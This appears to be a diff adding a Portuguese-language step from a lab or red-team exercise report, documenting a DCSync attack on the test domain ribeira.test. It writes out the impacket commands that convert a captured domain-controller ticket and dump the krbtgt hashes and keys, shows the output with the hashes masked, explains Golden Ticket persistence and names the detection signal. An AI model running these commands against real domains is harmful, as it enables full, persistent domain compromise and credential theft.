@@ -1,0 +1,27 @@
+AT-06 — DCSync com o TGT do DC (extração da krbtgt)
+Kali -> DC01 (192.168.64.10)
+Janela de tempo (WET = UTC): DCSync ~2026-11-29 19:12–19:18
+
+Com o TGT do DC01$ capturado, converteu-se o bilhete e pediu-se replicacao ao proprio DC:
+
+  $ echo '<base64 do DC01$>' | base64 -d > dc01.kirbi
+  $ impacket-ticketConverter dc01.kirbi dc01.ccache
+    [+] done
+  $ KRB5CCNAME=$PWD/dc01.ccache impacket-secretsdump -k -no-pass -dc-ip 192.168.64.10 \
+        -just-dc-user krbtgt 'ribeira.test/DC01$@DC01.ribeira.test'
+
+  [*] Dumping Domain Credentials
+  [*] Using the DRSUAPI method to get NTDS.DIT secrets
+  krbtgt:502:aad3b435b51404eeaad3b435b51404ee:********:::        (NT hash tapado)
+  [*] Kerberos keys grabbed
+  krbtgt:aes256-cts-hmac-sha1-96:********
+  krbtgt:aes128-cts-hmac-sha1-96:********
+  [*] Cleaning up...
+
+Resultado:
+  Hash e chaves AES da conta krbtgt em poder do atacante = chave-mestra do dominio.
+  Permite forjar Golden Tickets (qualquer identidade, incluindo Domain Admin),
+  que continuam validos mesmo depois de mudar passwords de utilizadores.
+  Compromisso total e PERSISTENTE do dominio ribeira.test.
+
+  A conta DC01$ (uma conta de computador, nao um admin) fez a replicacao — o sinal de deteção.
